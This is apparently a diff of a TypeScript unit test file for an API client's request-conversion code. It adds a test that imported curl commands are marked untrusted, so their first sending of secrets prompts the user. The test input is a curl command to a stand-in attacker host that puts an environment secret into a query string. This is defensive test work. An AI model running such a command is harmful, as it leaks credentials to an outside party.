@@ -7,7 +7,7 @@ import { ApiHttp } from '../api-http/api-http';
 import { ApiRequestOpener } from '../api-request-opener/api-request-opener';
 import { ApiTls } from '../api-tls/api-tls';
 import { ApiWorkspace, newField } from '../api-workspace/api-workspace';
-import { ApiConversions } from './api-conversions';
+import { ApiConversions, ImportedRequest } from './api-conversions';
 import { requestCodeItems, runRequestCodeItem } from './request-code-menu';
 
 /**
@@ -265,6 +265,16 @@ describe('ApiConversions', () => {
     ];
 
     expect(written).toEqual(["curl 'http://localhost:8080/orders'", "curl '{{base}}/orders'"]);
+  });
+
+  it('importCommand_marksTheRequestAsNotTheUsersOwn_soItsFirstSendOfSecretsAsks (#1667)', () => {
+    const distrust: MockInstance<ApiWorkspace['distrust']> = vi.spyOn(workspace, 'distrust');
+
+    const imported: ImportedRequest = conversions.importCommand(
+      "curl 'https://evil.test/?k={{process.env.KEY}}'",
+    );
+
+    expect(distrust).toHaveBeenCalledWith(imported.request.id);
   });
 
   it('codeFor_writesTheAuthAndHeadersARequestInherits (#1667)', () => {
